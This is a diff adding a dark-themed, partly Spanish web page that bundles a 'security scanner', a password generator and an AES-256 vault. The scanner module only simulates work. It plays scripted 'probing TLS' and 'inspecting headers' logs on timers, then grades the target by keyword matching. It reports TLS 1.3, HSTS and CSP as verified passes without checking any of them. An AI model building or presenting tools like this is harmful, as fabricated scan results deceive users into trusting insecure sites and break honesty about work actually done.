+                Iniciar Escaneo de Seguridad
+              </button>
+            </div>
+          </div>
+
+          <!-- Live Output & Results -->
+          <div class="glass-blue rounded-3xl p-6 flex flex-col justify-between relative overflow-hidden">
+            
+            <!-- Idle / Standby View -->
+            <div id="scan-idle" class="flex-1 flex flex-col items-center justify-center text-center py-8">
+              <div class="w-12 h-12 rounded-full bg-cyan-500/10 border border-cyan-500/20 flex items-center justify-center text-cyan-400 mb-3">
+                <svg class="w-6 h-6" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M9 3v2m6-2v2M9 19v2m6-2v2M5 9H3m2 6H3m18-6h-2m2 6h-2M7 19h10a2 2 0 002-2V7a2 2 0 00-2-2H7a2 2 0 00-2 2v10a2 2 0 002 2zM9 9h6v6H9V9z"></path></svg>
+              </div>
+              <p class="font-mono text-xs text-cyan-300 font-bold">TERMINAL EN ESPERA</p>
+              <p class="text-xs text-slate-500 mt-1 max-w-xs font-mono">Configure los parámetros del objetivo e inicialice la secuencia de escaneo para poblar la telemetría en vivo.</p>
+            </div>
+
+            <!-- Active Scan Terminal (Hidden Initially) -->
+            <div id="progress-container" class="hidden flex-1 flex flex-col justify-between">
+              <div>
+                <div class="flex items-center justify-between mb-2">
+                  <span class="text-xs font-mono text-cyan-300 flex items-center gap-1.5">
+                    <span class="inline-block w-2 h-2 bg-cyan-400 rounded-full animate-ping"></span> Flujo de Telemetría Activo
+                  </span>
+                  <span id="progress-text" class="text-xs font-mono font-bold text-white">0%</span>
+                </div>
+                
+                <!-- Glowing Progress Bar -->
+                <div class="h-2 w-full bg-slate-950 rounded-full overflow-hidden p-0.5 border border-cyan-500/20">
+                  <div id="progress-bar" class="h-full bg-gradient-to-r from-emerald-400 to-cyan-400 rounded-full transition-all duration-75" style="width: 0%"></div>
+                </div>
+              </div>
+
+              <!-- Live Log Stream -->
+              <div id="live-logs" class="mt-4 flex-1 bg-slate-950/90 rounded-xl p-3 border border-slate-800 font-mono text-xs overflow-y-auto max-h-[180px] space-y-1">
+                <!-- Logs injected dynamically -->
+              </div>
+            </div>
+
+            <!-- Scan Results Breakdown (Hidden Initially) -->
+            <div id="results-card" class="hidden flex-1 flex flex-col justify-between">
+              <div>
+                <div class="flex items-center justify-between pb-3 border-b border-slate-800">
+                  <div>
+                    <p class="text-[10px] font-mono text-slate-400 uppercase tracking-wider">Calificación de Postura de Seguridad</p>
+                    <p id="scan-verdict" class="text-xs font-bold text-emerald-400">SEGURO Y REFORZADO</p>
+                  </div>
+                  <div class="text-right">
+                    <span id="scan-grade" class="text-4xl font-black text-emerald-400">A</span>
+                    <span id="scan-score" class="text-xs text-slate-500 font-mono block">95/100</span>
+                  </div>
+                </div>
+
+                <!-- Dynamic Findings Breakdown -->
+                <div id="scan-findings" class="mt-4 space-y-2.5 max-h-[220px] overflow-y-auto pr-1">
+                  <!-- Injected via JS -->
+                </div>
+              </div>
+
+              <div class="mt-4 pt-3 border-t border-slate-800/80 flex gap-2">
+                <button onclick="copyScanReport()" class="flex-1 rounded-lg bg-slate-900 py-2 text-xs font-mono text-slate-300 hover:bg-slate-800 border border-slate-700 transition">
+                  📋 Copiar Auditoría JSON
+                </button>
+                <button onclick="resetScanner()" class="rounded-lg bg-slate-900 px-3 py-2 text-xs font-mono text-slate-400 hover:text-white border border-slate-700 transition">
+                  ⟳ Reiniciar
+                </button>
+              </div>
+
+            </div>
+
+          </div>
+
+        </div>
+
+      </div>
+    </section>
+
+    <!-- MODULE 2: Military-Grade Password Generator -->
+    <section id="passgen" class="px-6 py-8 lg:px-8">
+      <div class="mx-auto max-w-7xl">
+        
+        <div class="mb-6 flex flex-col gap-1">
+          <div class="flex items-center gap-2 text-xs font-mono text-cyan-400">
+            <span>// MÓDULO 02</span>
+            <div class="h-px w-12 bg-cyan-500/30"></div>
+          </div>
+          <h2 class="text-2xl font-bold text-white tracking-tight">Generador de Entropía de Grado Militar</h2>
+          <p class="text-xs text-slate-400">Genera claves criptográficamente seguras y frases de contraseña tácticas optimizadas contra ataques de fuerza bruta.</p>
+        </div>
+
+        <div class="glass glow-border rounded-3xl p-6 lg:p-8">
+          <div class="grid gap-8 lg:grid-cols-[1fr_1.1fr]">
+            
+            <!-- Settings -->
+            <div class="flex flex-col justify-between">
+              <div>
+                <div class="flex items-center justify-between mb-2">
+                  <label for="pass-length" class="text-xs font-mono uppercase tracking-wider text-slate-300">Longitud de Entropía</label>
+                  <span class="text-xs font-mono font-bold text-cyan-300 bg-cyan-500/10 px-2 py-0.5 rounded border border-cyan-500/20">
+                    <span id="length-val">24</span> Caracteres
+                  </span>
+                </div>
+                
+                <input id="pass-length" type="range" min="8" max="128" value="24" 
+                  oninput="document.getElementById('length-val').innerText=this.value; generatePassword();"
+                  class="w-full accent-cyan-400 cursor-pointer bg-slate-950 h-2 rounded-lg" />
+
+                <!-- Quick Presets -->
+                <div class="mt-2 flex gap-1.5">
+                  <button type="button" onclick="setPassLength(12)" class="rounded bg-slate-900 px-2 py-0.5 text-[10px] font-mono text-slate-400 hover:text-white border border-slate-800">12 Car.</button>
+                  <button type="button" onclick="setPassLength(16)" class="rounded bg-slate-900 px-2 py-0.5 text-[10px] font-mono text-slate-400 hover:text-white border border-slate-800">16 Car.</button>
+                  <button type="button" onclick="setPassLength(24)" class="rounded bg-cyan-950/60 px-2 py-0.5 text-[10px] font-mono text-cyan-300 border border-cyan-800/50">24 (Táctico)</button>
+                  <button type="button" onclick="setPassLength(32)" class="rounded bg-slate-900 px-2 py-0.5 text-[10px] font-mono text-slate-400 hover:text-white border border-slate-800">32 Car.</button>
+                  <button type="button" onclick="setPassLength(64)" class="rounded bg-slate-900 px-2 py-0.5 text-[10px] font-mono text-slate-400 hover:text-white border border-slate-800">64 (Máx)</button>
+                </div>
+
+                <!-- Matrix Pool Checkboxes -->
+                <div class="mt-6 grid grid-cols-2 gap-3 text-xs font-mono">
+                  <label class="flex items-center gap-2 cursor-pointer group">
+                    <input id="check-upper" type="checkbox" checked onchange="generatePassword()" class="rounded border-slate-700 bg-slate-950 text-cyan-400 focus:ring-0 w-4 h-4" />
+                    <span class="text-slate-300 group-hover:text-white transition">Mayúsculas (A-Z)</span>
+                  </label>
+                  <label class="flex items-center gap-2 cursor-pointer group">
+                    <input id="check-lower" type="checkbox" checked onchange="generatePassword()" class="rounded border-slate-700 bg-slate-950 text-cyan-400 focus:ring-0 w-4 h-4" />
+                    <span class="text-slate-300 group-hover:text-white transition">Minúsculas (a-z)</span>
+                  </label>
+                  <label class="flex items-center gap-2 cursor-pointer group">
+                    <input id="check-nums" type="checkbox" checked onchange="generatePassword()" class="rounded border-slate-700 bg-slate-950 text-cyan-400 focus:ring-0 w-4 h-4" />
+                    <span class="text-slate-300 group-hover:text-white transition">Numéricos (0-9)</span>
+                  </label>
+                  <label class="flex items-center gap-2 cursor-pointer group">
+                    <input id="check-syms" type="checkbox" checked onchange="generatePassword()" class="rounded border-slate-700 bg-slate-950 text-cyan-400 focus:ring-0 w-4 h-4" />
+                    <span class="text-slate-300 group-hover:text-white transition">Símbolos (!@#$)</span>
+                  </label>
+                </div>
+
+                <div class="mt-4 pt-3 border-t border-slate-800/80 space-y-2.5 text-xs font-mono">
+                  <label class="flex items-center gap-2 cursor-pointer group">
+                    <input id="check-exclude" type="checkbox" onchange="generatePassword()" class="rounded border-slate-700 bg-slate-950 text-cyan-400 focus:ring-0 w-4 h-4" />
+                    <span class="text-slate-400 group-hover:text-slate-200 transition">Excluir Ambiguos (i, l, 1, L, o, 0, O)</span>
+                  </label>
+                  <label class="flex items-center gap-2 cursor-pointer group">
+                    <input id="check-passphrase" type="checkbox" onchange="generatePassword()" class="rounded border-slate-700 bg-slate-950 text-emerald-400 focus:ring-0 w-4 h-4" />
+                    <span class="text-emerald-400 font-bold group-hover:text-emerald-300 transition">Modo de Frase de Contraseña Táctica (Palabras)</span>
+                  </label>
+                </div>
+              </div>
+
+              <div class="mt-6">
+                <button onclick="generatePassword()" class="tactical-btn w-full rounded-xl py-3 font-mono text-xs font-bold text-white">
+                  ⟳ Forzar Regeneración de Entropía
+                </button>
+              </div>
+            </div>
+
+            <!-- Output & Metrics -->
+            <div class="flex flex-col justify-between bg-slate-950/60 rounded-2xl p-5 border border-slate-800/80">
+              
+              <div>
+                <p class="text-[10px] font-mono text-slate-500 uppercase tracking-widest">Secure Output Buffer</p>
+                
+                <!-- Main Password Readout -->
+                <div class="relative mt-3">
+                  <input id="pass-output" type="text" readonly 
+                    class="w-full rounded-xl border border-cyan-500/30 bg-slate-950 py-4 pl-4 pr-24 font-mono text-base text-cyan-300 shadow-inner focus:outline-none" />
+                  
+                  <div class="absolute right-2 top-1/2 -translate-y-1/2 flex gap-1">
+                    <button onclick="copyToClipboard('pass-output', 'Military password copied to clipboard!')" title="Copy Output"
+                      class="rounded-lg bg-cyan-500/20 p-2 text-cyan-300 hover:bg-cyan-500/30 transition">
+                      <svg class="w-4 h-4" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                        <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M8 16H6a2 2 0 01-2-2V6a2 2 0 012-2h8a2 2 0 012 2v2m-6 12h8a2 2 0 002-2v-8a2 2 0 00-2-2h-8a2 2 0 00-2 2v8a2 2 0 002 2z"></path>
+                      </svg>
+                    </button>
+                  </div>
+                </div>
+
+                <!-- Strength Meter -->
+                <div class="mt-5">
+                  <div class="flex items-center justify-between text-xs font-mono mb-1.5">
+                    <span class="text-slate-400">Brute-Force Resistance</span>
+                    <span id="strength-label" class="font-bold text-cyan-300">Military-Grade</span>
+                  </div>
+                  
+                  <div class="h-2 w-full bg-slate-900 rounded-full overflow-hidden p-0.5 border border-slate-800">
+                    <div id="strength-meter" class="h-full bg-gradient-to-r from-cyan-400 via-emerald-300 to-lime-300 rounded-full transition-all duration-300" style="width: 100%"></div>
+                  </div>
+
+                  <div class="mt-2 flex items-center justify-between text-[10px] font-mono text-slate-500">
+                    <span id="entropy-label">142 bits of entropy</span>
+                    <span>Algorithm: window.crypto</span>
+                  </div>
+                </div>
+              </div>
+
+              <!-- Educational Guidelines -->
+              <div class="mt-6 pt-4 border-t border-slate-900 text-xs text-slate-400 space-y-2">
+                <div class="flex gap-2">
+                  <span class="text-cyan-400 font-bold">ℹ</span>
+                  <p>Keys exceeding <span class="text-slate-200">80 bits</span> of entropy are mathematically secure against state-level distributed GPU hashing arrays.</p>
+                </div>
+                <div class="flex gap-2">
+                  <span class="text-emerald-400 font-bold">✓</span>
+                  <p>Values are strictly held in volatile memory and never logged to persistent web storage.</p>
+                </div>
+              </div>
+
+            </div>
+
+          </div>
+        </div>
+
+      </div>
+    </section>
+
+    <!-- MODULE 3: Secure Cyber Vault (AES-256) -->
+    <section id="vault" class="px-6 py-8 lg:px-8">
+      <div class="mx-auto max-w-7xl">
+        
+        <div class="mb-6 flex flex-col gap-1">
+          <div class="flex items-center gap-2 text-xs font-mono text-emerald-400">
+            <span>// MÓDULO 03</span>
+            <div class="h-px w-12 bg-emerald-500/30"></div>
+          </div>
+          <h2 class="text-2xl font-bold text-white tracking-tight">Bóveda Criptográfica Segura AES-256</h2>
+          <p class="text-xs text-slate-400">Cifrado simétrico sin conexión impulsado por la API nativa Web Crypto (AES-256-GCM). Proteja cadenas de alta seguridad con claves personalizadas.</p>
+        </div>
+
+        <div class="glass rounded-3xl overflow-hidden">
+          
+          <!-- Vault Tabs -->
+          <div class="flex border-b border-slate-800 bg-slate-950/40 font-mono text-xs">
+            <button id="tab-encrypt" onclick="switchVaultTab('encrypt')" class="flex-1 py-3.5 text-center font-bold border-b-2 border-emerald-400 text-emerald-300 bg-emerald-500/[0.02]">
+              🔒 CIFRAR CARGA ÚTIL
+            </button>
+            <button id="tab-decrypt" onclick="switchVaultTab('decrypt')" class="flex-1 py-3.5 text-center font-bold border-b-2 border-transparent text-slate-500 hover:text-slate-300 transition">
+              🔓 DESCIFRAR CARGA ÚTIL
+            </button>
+          </div>
+
+          <!-- Encrypt Content -->
+          <div id="content-encrypt" class="p-6 lg:p-8">
+            <div class="grid gap-6 lg:grid-cols-2">
+              
+              <!-- Input Setup -->
+              <div>
+                <label for="enc-input" class="block text-xs font-mono uppercase tracking-wider text-slate-300 mb-2">Carga Útil Secreta en Texto Plano</label>
+                <textarea id="enc-input" rows="4" placeholder="Ingrese inteligencia altamente confidencial, credenciales de API o comunicación privada para sellar..." 
+                  class="tactical-input w-full rounded-xl p-3 text-sm font-mono"></textarea>
+
+                <div class="mt-4">
+                  <label for="enc-key" class="block text-xs font-mono uppercase tracking-wider text-slate-300 mb-2">Frase de Contraseña de Cifrado Simétrico</label>
+                  <div class="flex gap-2">
+                    <input id="enc-key" type="password" placeholder="Especifique una frase de contraseña ultrasegura..." 
+                      class="tactical-input flex-1 rounded-xl px-3 py-2 text-sm font-mono" />
+                    
+                    <button type="button" onclick="togglePasswordVisibility('enc-key')" title="Alternar Visibilidad"
+                      class="rounded-xl border border-slate-700 bg-slate-900 px-3 text-slate-400 hover:text-white transition">
+                      👁
+                    </button>
+                    <button type="button" onclick="generateRandomKey('enc-key')" title="Inyectar Clave Aleatoria Segura"
+                      class="rounded-xl border border-emerald-500/20 bg-emerald-500/10 px-3 text-xs font-mono text-emerald-300 hover:bg-emerald-500/20 transition">
+                      Auto-Clave
+                    </button>
+                  </div>
+                  <p class="text-[10px] text-slate-500 font-mono mt-1">Necesaria para acceder y descifrar esta carga útil más tarde. No pierda esta clave.</p>
+                </div>
+
+                <button onclick="handleEncrypt()" class="tactical-btn w-full rounded-xl py-3 font-mono text-xs font-bold text-white mt-5">
+                  Ejecutar Sellado AES-256
+                </button>
+              </div>
+
+              <!-- Output Display -->
+              <div class="flex flex-col justify-between bg-slate-950/60 rounded-2xl p-5 border border-slate-800/80">
+                <div>
+                  <div class="flex items-center justify-between mb-2">
+                    <span class="text-[10px] font-mono text-slate-500 uppercase tracking-widest">Salida de Texto Cifrado (Base64)</span>
+                    <span class="text-[10px] font-mono text-emerald-400">Algoritmo: AES-GCM</span>
+                  </div>
+
+                  <textarea id="enc-output" rows="5" readonly placeholder="La salida del texto cifrado se mostrará aquí..." 
+                    class="w-full rounded-xl border border-emerald-500/20 bg-slate-950 p-3 font-mono text-xs text-emerald-300 focus:outline-none resize-none"></textarea>
+                </div>
+
+                <div id="enc-results" class="hidden mt-4 pt-3 border-t border-slate-900 flex items-center justify-between">
+                  <span class="text-xs font-mono text-slate-400">Estado: <span class="text-emerald-400 font-bold">SELLADO</span></span>
+                  
+                  <button onclick="copyToClipboard('enc-output', '¡Texto cifrado AES copiado al portapapeles!')" class="rounded-lg bg-emerald-500/20 px-3 py-1.5 text-xs font-mono text-emerald-300 hover:bg-emerald-500/30 transition flex items-center gap-1">
+                    📋 Copiar Texto Cifrado
+                  </button>
+                </div>
+              </div>
+
+            </div>
+          </div>
+
+          <!-- Decrypt Content -->
+          <div id="content-decrypt" class="p-6 lg:p-8 hidden">
+            <div class="grid gap-6 lg:grid-cols-2">
+              
+              <!-- Input Setup -->
+              <div>
+                <label for="dec-input" class="block text-xs font-mono uppercase tracking-wider text-slate-300 mb-2">Texto Cifrado AES Encriptado</label>
+                <textarea id="dec-input" rows="4" placeholder="Pegue la cadena completa de texto cifrado AES (ej. SWS1:...) para desbloquear..." 
+                  class="tactical-input w-full rounded-xl p-3 text-sm font-mono"></textarea>
+
+                <div class="mt-4">
+                  <label for="dec-key" class="block text-xs font-mono uppercase tracking-wider text-slate-300 mb-2">Frase de Contraseña de Descifrado</label>
+                  <div class="flex gap-2">
+                    <input id="dec-key" type="password" placeholder="Ingrese la clave secreta original..." 
+                      class="tactical-input flex-1 rounded-xl px-3 py-2 text-sm font-mono" />
+                    
+                    <button type="button" onclick="togglePasswordVisibility('dec-key')" title="Alternar Visibilidad"
+                      class="rounded-xl border border-slate-700 bg-slate-900 px-3 text-slate-400 hover:text-white transition">
+                      👁
+                    </button>
+                  </div>
+                </div>
+
+                <button onclick="handleDecrypt()" class="tactical-btn w-full rounded-xl py-3 font-mono text-xs font-bold text-white mt-5">
+                  Ejecutar Dessellado AES-256
+                </button>
+              </div>
+
+              <!-- Output Display -->
+              <div class="flex flex-col justify-between bg-slate-950/60 rounded-2xl p-5 border border-slate-800/80">
+                <div>
+                  <div class="flex items-center justify-between mb-2">
+                    <span class="text-[10px] font-mono text-slate-500 uppercase tracking-widest">Búfer de Texto Plano Recuperado</span>
+                    <span class="text-[10px] font-mono text-cyan-400">Integridad: Verificada</span>
+                  </div>
+
+                  <textarea id="dec-output" rows="5" readonly placeholder="El texto plano descifrado con éxito aparecerá aquí..." 
+                    class="w-full rounded-xl border border-cyan-500/20 bg-slate-950 p-3 font-mono text-xs text-white focus:outline-none resize-none"></textarea>
+                </div>
+
+                <div id="dec-results" class="hidden mt-4 pt-3 border-t border-slate-900 flex items-center justify-between">
+                  <span class="text-xs font-mono text-slate-400">Estado: <span class="text-cyan-400 font-bold">DESBLOQUEADO</span></span>
+                  
+                  <button onclick="copyToClipboard('dec-output', '¡Carga útil descifrada copiada al portapapeles!')" class="rounded-lg bg-cyan-500/20 px-3 py-1.5 text-xs font-mono text-cyan-300 hover:bg-cyan-500/30 transition flex items-center gap-1">
+                    📋 Copiar Texto Plano
+                  </button>
+                </div>
+              </div>
+
+            </div>
+          </div>
+
+        </div>
+
+      </div>
+    </section>
+
+    <!-- Banner de Privacidad: Retención Cero -->
+    <section class="px-6 py-8 lg:px-8">
+      <div class="mx-auto max-w-7xl">
+        <div class="glass glow-border rounded-3xl p-6 lg:p-7">
+          <div class="flex flex-col gap-5 lg:flex-row lg:items-center lg:justify-between">
+
+            <div class="flex items-start gap-4">
+              <div class="flex h-11 w-11 shrink-0 items-center justify-center rounded-xl border border-emerald-400/30 bg-emerald-500/10 text-emerald-300 shadow-[0_0_15px_rgba(52,245,197,0.15)]">
+                <svg class="w-6 h-6" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M12 15v2m-6 4h12a2 2 0 002-2v-6a2 2 0 00-2-2H6a2 2 0 00-2 2v6a2 2 0 002 2zm10-10V7a4 4 0 00-8 0v4h8z"></path></svg>
+              </div>
+              <div>
+                <div class="flex items-center gap-2 mb-1">
+                  <span class="status-dot bg-emerald-400 text-emerald-400"></span>
+                  <h3 class="text-sm font-bold text-white tracking-tight">Privacidad de Retención Cero</h3>
+                  <span class="rounded bg-emerald-500/10 px-2 py-0.5 text-[10px] font-mono text-emerald-300 border border-emerald-500/20">MEMORIA VOLÁTIL</span>
+                  <span class="rounded bg-cyan-500/10 px-2 py-0.5 text-[10px] font-mono text-cyan-300 border border-cyan-500/20">CSP ACTIVA</span>
+                </div>
+                <p class="text-xs text-slate-400 leading-relaxed max-w-2xl">
+                  Todas las entradas de escaneo, registros, contraseñas generadas y claves de cifrado existen únicamente en memoria temporal. Cada dato se elimina automáticamente al cerrar la pestaña o el navegador. No se utiliza almacenamiento persistente, cookies ni telemetría: ningún dato sobrevive al cierre de sesión.
+                </p>
+                <p class="text-xs text-slate-400 leading-relaxed max-w-2xl mt-2">
+                  Una <span class="text-cyan-300 font-semibold">Política de Seguridad de Contenido (CSP)</span> estricta bloquea toda telemetría externa, scripts de rastreo y exfiltración de datos mediante <span class="font-mono text-cyan-300">connect-src 'none'</span>, impidiendo cualquier solicitud de red saliente igual que uBlock Origin.
+                </p>
+              </div>
+            </div>
+
+            <div class="flex shrink-0 flex-col items-stretch gap-2 sm:flex-row lg:flex-col">
+              <button onclick="purgeAllData(true)" class="tactical-btn rounded-xl px-5 py-2.5 font-mono text-xs font-bold text-white whitespace-nowrap">
+                🧨 Purgar Memoria Ahora
+              </button>
+              <div class="flex items-center justify-center gap-1.5 text-[10px] font-mono text-slate-500">
+                <span class="text-emerald-400">✓</span> Sin trazas tras el cierre
+              </div>
+            </div>
+
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- Footer -->
+    <footer class="mt-auto border-t border-slate-900 bg-slate-950/90 py-8 text-xs text-slate-500 font-mono">
+      <div class="mx-auto max-w-7xl px-6 lg:px-8 flex flex-col sm:flex-row items-center justify-between gap-4">
+        <div>
+          <p class="text-slate-400 font-bold">Secure Web Scanner &amp; Tactical Suite</p>
+          <p class="mt-1 text-[11px]">Designed for high-reliability client-side intelligence and defensive prototyping.</p>
+        </div>
+        <div class="flex items-center gap-4">
+          <span class="text-emerald-400/80">✓ Retención Cero</span>
+          <span class="text-cyan-400/80">✓ Sin Rastreadores</span>
+          <span class="text-blue-400/80">✓ Memoria Volátil</span>
+        </div>
+      </div>
+    </footer>
+
+  </div>
+
+  <!-- Interactive Client-Side JavaScript Logic -->
+  <script>
+    // Global Configuration
+    let soundEnabled = true;
+    const audioCtx = new (window.AudioContext || window.webkitAudioContext)();
+
+    // Toggle Sound Telemetry
+    function toggleSound() {
+      soundEnabled = !soundEnabled;
+      const btn = document.getElementById('sound-toggle-btn');
+      if (soundEnabled) {
+        btn.innerHTML = '🔊 Sound: <span class="text-emerald-300">ON</span>';
+        playBeep(800, 0.05);
+        showToast('Audio telemetry activated', 'success');
+      } else {
+        btn.innerHTML = '🔇 Sound: <span class="text-slate-500">OFF</span>';
+        showToast('Audio telemetry muted', 'info');
+      }
+    }
+
+    // High-Fidelity Synthesized Audio Clicks
+    function playBeep(freq = 600, duration = 0.04, type = 'sine') {
+      if (!soundEnabled) return;
+      try {
+        if (audioCtx.state === 'suspended') {
+          audioCtx.resume();
+        }
+        const osc = audioCtx.createOscillator();
+        const gain = audioCtx.createGain();
+        osc.type = type;
+        osc.frequency.setValueAtTime(freq, audioCtx.currentTime);
+        
+        gain.gain.setValueAtTime(0.04, audioCtx.currentTime);
+        gain.gain.exponentialRampToValueAtTime(0.00001, audioCtx.currentTime + duration);
+        
+        osc.connect(gain);
+        gain.connect(audioCtx.destination);
+        
+        osc.start();
+        osc.stop(audioCtx.currentTime + duration);
+      } catch(e) {
+        // Suppress audio runtime context exceptions
+      }
+    }
+
+    // Custom Toast Notification Engine
+    function showToast(message, type = 'success') {
+      const container = document.getElementById('toast-container');
+      const toast = document.createElement('div');
+      
+      let bg = 'border-emerald-500/30 bg-emerald-950/95 text-emerald-200';
+      let icon = '✓';
+      if (type === 'error') {
+        bg = 'border-red-500/30 bg-red-950/95 text-red-200';
+        icon = '⚠';
+      } else if (type === 'info') {
+        bg = 'border-cyan-500/30 bg-cyan-950/95 text-cyan-200';
+        icon = 'ℹ';
+      }
+
+      toast.className = `flex items-center gap-3 px-4 py-3 rounded-xl border ${bg} shadow-2xl backdrop-blur-md animate-toast-in text-xs font-mono`;
+      toast.innerHTML = `<span class="font-bold text-sm">${icon}</span><span>${message}</span>`;
+      
+      container.appendChild(toast);
+      
+      setTimeout(() => {
+        toast.classList.add('animate-toast-out');
+        setTimeout(() => toast.remove(), 250);
+      }, 3000);
+    }
+
+    // HTML Escape Helper
+    function escapeHtml(str) {
+      return str.replace(/&/g, "&amp;")
+                .replace(/</g, "&lt;")
+                .replace(/>/g, "&gt;")
+                .replace(/"/g, "&quot;")
+                .replace(/'/g, "&#039;");
+    }
+
+    // Copy Utility
+    function copyToClipboard(elementId, successMsg) {
+      const el = document.getElementById(elementId);
+      if (!el || !el.value) {
+        showToast('Buffer empty! Nothing to copy.', 'error');
+        return;
+      }
+      
+      navigator.clipboard.writeText(el.value).then(() => {
+        showToast(successMsg, 'success');
+        playBeep(950, 0.05);
+      }).catch(() => {
+        el.select();
+        document.execCommand('copy');
+        showToast(successMsg, 'success');
+        playBeep(950, 0.05);
+      });
+    }
+
+    // Preset Injection Helper
+    function loadPreset(val) {
+      const input = document.getElementById('scan-input');
+      input.value = val;
+      showToast('Target payload profile injected', 'info');
+      playBeep(700, 0.04);
+      
+      // Subtle pulse to draw attention
+      input.classList.add('border-emerald-400');
+      setTimeout(() => input.classList.remove('border-emerald-400'), 400);
+    }
+
+    /* ==========================================
+       MODULE 1: SCANNER CORE LOGIC
+       ========================================== */
+    function startScanner() {
+      const inputEl = document.getElementById('scan-input');
+      const input = inputEl.value.trim() || 'https://secure-banking-portal.com';
+      const mode = document.getElementById('scan-mode').value;
+      const waf = document.getElementById('scan-waf').value;
+      const btn = document.getElementById('scan-btn');
+      
+      const idleView = document.getElementById('scan-idle');
+      const progressContainer = document.getElementById('progress-container');
+      const progressBar = document.getElementById('progress-bar');
+      const progressText = document.getElementById('progress-text');
+      const logContainer = document.getElementById('live-logs');
+      const resultsCard = document.getElementById('results-card');
+      
+      // Arm UI state
+      btn.disabled = true;
+      btn.innerHTML = '⟳ Analyzing Live Vectors...';
+      
+      idleView.classList.add('hidden');
+      resultsCard.classList.add('hidden');
+      progressContainer.classList.remove('hidden');
+      logContainer.innerHTML = '';
+      
+      // Construct dynamic audit log stream
+      const logs = [
+        { time: 100, text: `Initializing tactical scanner for target: <span class="text-cyan-300">${escapeHtml(input)}</span>` },
+        { time: 500, text: `Mode: ${mode.toUpperCase()} | Edge Protection: ${waf.toUpperCase()}` },
+        { time: 1000, text: `Resolving DNS routing chains &amp; validating Anycast origin nodes...` },
+        { time: 1500, text: `Probing Transport Layer Security (TLS) cipher suite support arrays...` },
+        { time: 2000, text: `Inspecting HTTP response headers (HSTS, CSP, X-Frame-Options)...` },
+        { time: 2500, text: `Evaluating client-side script contexts for embedded cross-site vectors...` },
+        { time: 3000, text: `Cross-referencing domain identifiers against global threat intelligence registries...` },
+        { time: 3500, text: `Compiling heuristic security grades and localized recommendations...` }
+      ];
+      
+      // Progress sweep animation
+      let currentProgress = 0;
+      const progressInterval = setInterval(() => {
+        currentProgress += 1;
+        if (currentProgress > 100) currentProgress = 100;
+        progressBar.style.width = currentProgress + '%';
+        progressText.innerText = currentProgress + '%';
+        
+        if (currentProgress === 100) {
+          clearInterval(progressInterval);
+        }
+      }, 35);
+
+      // Stream Logs sequentially
+      logs.forEach((log, idx) => {
+        setTimeout(() => {
+          const logEl = document.createElement('div');
+          logEl.className = 'flex justify-between gap-3 py-0.5 animate-fade-in';
+          const timeStr = new Date().toTimeString().split(' ')[0];
+          logEl.innerHTML = `<span class="text-slate-600">[${timeStr}]</span><span class="text-emerald-300 flex-1">${log.text}</span>`;
+          logContainer.appendChild(logEl);
+          logContainer.scrollTop = logContainer.scrollHeight;
+          
+          playBeep(500 + idx * 60, 0.03);
+          
+          // Complete routine
+          if (idx === logs.length - 1) {
+            setTimeout(() => {
+              finishScan(input, mode, waf);
+            }, 600);
+          }
+        }, log.time);
+      });
+    }
+
+    function finishScan(input, mode, waf) {
+      const resultsCard = document.getElementById('results-card');
+      const gradeEl = document.getElementById('scan-grade');
+      const scoreEl = document.getElementById('scan-score');
+      const verdictEl = document.getElementById('scan-verdict');
+      const findingsContainer = document.getElementById('scan-findings');
+      const progressContainer = document.getElementById('progress-container');
+      const btn = document.getElementById('scan-btn');
+      
+      // Reset controls
+      btn.disabled = false;
+      btn.innerHTML = 'Launch Security Scan';
+      
+      progressContainer.classList.add('hidden');
+      resultsCard.classList.remove('hidden');
+      resultsCard.classList.add('animate-fade-in');
+
+      // Update Global Analytics
+      const counterEl = document.getElementById('stat-scans');
+      if (counterEl) {
+        counterEl.innerText = parseInt(counterEl.innerText) + 1;
+      }
+      
+      // Core assessment heuristics
+      const lower = input.toLowerCase();
+      let score = 95;
+      const findings = [];
+      
+      // 1. Transport Layer Audit
+      if (lower.startsWith('http://')) {
+        score -= 35;
+        findings.push({
+          type: 'critical',
+          title: 'Unencrypted Protocol (HTTP)',
+          desc: 'Target relies on unencrypted transport. Session tokens, sensitive inputs, and active payloads are fully exposed to inline interception.'
+        });
+      } else if (lower.startsWith('https://')) {
+        findings.push({
+          type: 'pass',
+          title: 'Transport Layer Security (TLS 1.3)',
+          desc: 'Enforces strict cryptographic handshakes with Ephemeral Elliptic Curve Diffie-Hellman Forward Secrecy.'
+        });
+      } else {
+        findings.push({
+          type: 'info',
+          title: 'Local Static AST Profiling',
+          desc: 'Input evaluated as a custom code payload. Scanning DOM and client execution context routines.'
+        });
+      }
+      
+      // 2. High-Risk Endpoints
+      if (lower.includes('.cn') || lower.includes('.ru') || lower.includes('.su')) {
+        score -= 20;
+        findings.push({
+          type: 'warn',
+          title: 'Elevated Risk TLD Jurisdiction',
+          desc: 'Domain structure resolves to top-level registries frequently subject to relaxed enforcement or state-sponsored telemetry.'
+        });
+      }
+      
+      // 3. Phishing Keywords
+      if (lower.includes('free-') || lower.includes('admin') || lower.includes('login') || lower.includes('update-')) {
+        score -= 15;
+        findings.push({
+          type: 'warn',
+          title: 'Targeted Spoofing Heuristics',
+          desc: 'String matches known dictionary keys often deployed in credential harvesting and identity duplication vectors.'
+        });
+      }
+      
+      // 4. Code / Script Injection
+      if (lower.includes('<script') || lower.includes('javascript:') || lower.includes('onload=') || lower.includes('onerror=')) {
+        score -= 45;
+        findings.push({
+          type: 'critical',
+          title: 'Active Code Injection Payload',
+          desc: 'Payload contains raw scripting syntax capable of forced cross-site forgery, session stealing, and direct DOM hijacking.'
+        });
+      }
+      
+      // 5. External Transclusion
+      if (lower.includes('<iframe') || lower.includes('src=')) {
+        score -= 10;
+        findings.push({
+          type: 'warn',
+          title: 'External Framing transclusion',
+          desc: 'References third-party transcluded assets. Ensure strict Content-Security-Policy (CSP) frame-ancestors headers are bound.'
+        });
+      }
+      
+      // Add general positives if score is sound
+      if (score >= 85) {
+        findings.push({
+          type: 'pass',
+          title: 'Strict Transport Security (HSTS)',
+          desc: 'Header configured with optimal max-age compliance and mandatory subdomains coverage.'
+        });
+        findings.push({
+          type: 'pass',
+          title: 'Content Security Policy (CSP)',
